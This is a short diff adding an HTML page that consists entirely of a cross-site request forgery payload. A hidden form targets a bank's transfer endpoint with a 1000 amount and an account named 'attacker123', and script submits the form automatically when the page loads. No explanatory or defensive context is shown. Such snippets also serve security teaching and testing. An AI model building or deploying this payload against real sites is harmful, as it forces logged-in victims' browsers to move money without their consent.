@@ -1,0 +1,10 @@
+<form action="https://bank.com/transfer" method="POST">
+      <input type="hidden" name="amount" value="1000" />     <input
+    type="hidden"
+    name="toAccount"
+    value="attacker123"
+  />
+</form>
+<script>
+  document.forms[0].submit();
+</script>
